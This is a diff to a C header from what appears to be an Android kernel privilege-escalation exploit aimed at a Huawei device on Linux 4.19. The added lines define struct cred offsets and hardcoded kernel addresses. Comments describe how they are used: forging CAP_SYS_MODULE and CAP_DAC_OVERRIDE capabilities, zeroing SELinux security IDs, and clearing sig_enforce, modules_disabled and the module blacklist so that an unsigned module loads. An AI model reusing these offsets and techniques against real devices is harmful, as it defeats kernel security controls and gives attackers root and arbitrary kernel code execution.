@@ -66,12 +66,38 @@
 #define SLIDE_TASK_CRED_OFF 0x8b0
 #define SLIDE_TASK_COMM_OFF 0x8b8
 #define SLIDE_CRED_UID_OFF 0x04
+/* struct cred (4.19, CONFIG_KEYS+CONFIG_SECURITY, no DEBUG_CREDENTIALS):
+ * uid@4..fsgid@0x20, securebits@0x24, cap_inheritable@0x28, cap_permitted@0x30,
+ * cap_effective@0x38, cap_bset@0x40, cap_ambient@0x48, jit_keyring@0x50,
+ * keyrings@0x58..0x70, security@0x78, user@0x80, user_ns@0x88, group_info@0x90 */
+#define SLIDE_CRED_CAP_EFFECTIVE_OFF 0x38
+#define SLIDE_CRED_SECURITY_OFF 0x78
+
+/* P50-style KSU load prep (see slide_run_ksu_cred_prep):
+ *   SLIDE_KSU_CAP_VALUE_IMAGE - .bss tail scratch whose low 21 bits carry
+ *     CAP_SYS_MODULE (bit 16) and CAP_DAC_OVERRIDE (bit 1); KASLR slides are
+ *     2 MB aligned so the low 21 bits survive canon_addr().
+ *   SLIDE_SEC_ZERO_BLOB_IMAGE - 8 zero bytes (osid=0, sid=0) in symbol-free
+ *     .bss tail (NOT empty_zero_page: the rb_erase side store writes target
+ *     at value+8, which must not poison a page userspace maps). */
+#define SLIDE_KSU_CAP_VALUE_IMAGE 0xffffff800ab5c502ULL
+#define SLIDE_SEC_ZERO_BLOB_IMAGE 0xffffff800ab5c500ULL
 
 /* Risk reduction: a clobbered overlay can oops; if the device's init set
  * /proc/sys/kernel/panic_on_oops=1 that would reboot mid-run.  Leaf-zero it
  * first (mrx-w09 does the same).  Kernel default here is 0
  * (CONFIG_PANIC_ON_OOPS is not set), but Huawei may flip it at runtime. */
 #define SLIDE_PANIC_ON_OOPS_IMAGE 0xffffff800a83ac30ULL
+
+/* CONFIG_MODULE_SIG_FORCE=y: the module loader rejects unsigned modules
+ * (errno 126 ENOKEY) while sig_enforce is 1.  Leaf-zero it before insmod. */
+#define SLIDE_SIG_ENFORCE_IMAGE 0xffffff800a60ba98ULL
+
+/* init_module() EPERM: may_init_module() also rejects when modules_disabled
+ * is 1, and load_module() rejects blacklisted names (module_blacklist is a
+ * char * pointer).  Leaf-zero both before the load. */
+#define SLIDE_MODULES_DISABLED_IMAGE 0xffffff800a945a50ULL
+#define SLIDE_MODULE_BLACKLIST_IMAGE 0xffffff800a945a58ULL
 
 /* SELinux relax (kernel.elf static analysis, see TECHNICAL.md "SELinux"):
  * selinux_state.initialized is at +2; security_compute_av() returns
